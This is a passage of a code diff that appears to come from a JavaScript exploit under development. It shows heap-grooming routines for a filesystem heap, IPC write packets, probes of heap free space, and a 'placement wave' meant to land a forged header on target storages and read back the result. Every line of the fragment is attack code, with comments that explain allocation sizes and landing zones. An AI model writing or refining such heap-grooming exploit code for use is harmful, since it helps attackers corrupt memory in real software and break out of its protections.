+            buildWritePacket(probePacket, probeSource, COMMIT_FILE_BYTES, 0x4000);
+            sendIPC(prepared.commitFile, probePacket);
+        }
+
+        await waitMs(HEAD_PROBE_WINDOW_MS);
+
+        const probeAfter = sampleFree(readerSession, packet);
+        const windowDelta = probeBefore.ok && probeWindow.ok ? probeWindow.free - probeBefore.free : null;
+        const demandDelta = probeWindow.ok && probeAfter.ok ? probeAfter.free - probeWindow.free : null;
+
+        note("8 head probe: before=" + (probeBefore.ok ? hex(probeBefore.free) : "?") +
+            " window=" + (windowDelta === null ? "?" : signedHex(windowDelta)) +
+            " demand=" + (demandDelta === null ? "?" : signedHex(demandDelta)) +
+            " after=" + (probeAfter.ok ? hex(probeAfter.free) : "?") +
+            " wrote=" + (probePacket && probeSource ? "yes" : "no"));
+    }
 
     return {kick, last: after.ok ? after : base};
 }
@@ -2001,9 +2483,9 @@ async function runGroomingPipeline(readerSession, packet) {
         " target=" + hex(TARGET_BYTES_ESTIMATE));
 
     /*
-     * Armed here, before the shaping: the two session clones cost 0x1c0 each in the FS heap,
-     * and paying for them between step 6 and the release would land inside the window the
-     * wave is about to measure.
+     * Armed here, before the shaping: every session clone costs 0x1c0 in the FS heap, and
+     * paying for the guards' and drainers' between step 6 and the release would land inside
+     * the window the wave is about to measure.
      */
     const armed = preparePlacementWave(readerSession);
     let wave = null;
@@ -2011,6 +2493,7 @@ async function runGroomingPipeline(readerSession, packet) {
     if (armed.ok) {
         wave = armed;
         note("wave armed: guards=" + armed.guards.length +
+            " drainers=" + armed.drainers.length +
             " signal=" + hex(armed.signal) +
             " mountObjId=" + armed.mountObjId +
             " armCommit=0x" + (armed.armCommit >>> 0).toString(16) +
@@ -2427,11 +2910,15 @@ async function runGroomingPipeline(readerSession, packet) {
     pageBlock.push(synchronizer.objects[ORDER.synchronizerPermanent]);
 
     /*
-     * The targets join the readback set: they are the storages the forged way can land on, and
-     * the arming candidate is only one of them.
+     * The readback set: the candidate (a session handle, opened at arm) plus every step 6
+     * target. The targets are the storages the forged header can reach -- their entry caches
+     * are what the grooming places directly above P -- and the candidate's own cache was
+     * allocated before the shaping, far above the landing zone, so it can only ever read
+     * "original". The targets are domain objects and the wave reads them through the arena
+     * session's table, not with the session-form ipcStorageRead that cannot address them.
      */
     if (wave) {
-        wave.readbackHandles = [wave.candidate, ...targets];
+        wave.readbackTargets = targets;
     }
 
     const fired = await runPlacementWave({readerSession, packet, arena, block: pageBlock,
@@ -2461,6 +2948,7 @@ async function runGroomingPipeline(readerSession, packet) {
 
     if (wave) {
         wave.guards.forEach(guard => closeHandle(guard.handle));
+        wave.drainers.forEach(drainer => closeHandle(drainer.handle));
 
         if (wave.padHandle) {
             closeHandle(wave.padHandle);
@@ -2470,9 +2958,9 @@ async function runGroomingPipeline(readerSession, packet) {
         closeHandle(wave.triggerHandle);
         closeHandle(wave.candidate);
 
-        if (wave.chargeFile) {
-            closeHandle(wave.chargeFile);
-            wave.chargeFile = 0;
+        if (wave.commitFile) {
+            closeHandle(wave.commitFile);
+            wave.commitFile = 0;
         }
 
         if (wave.commitHandle) {
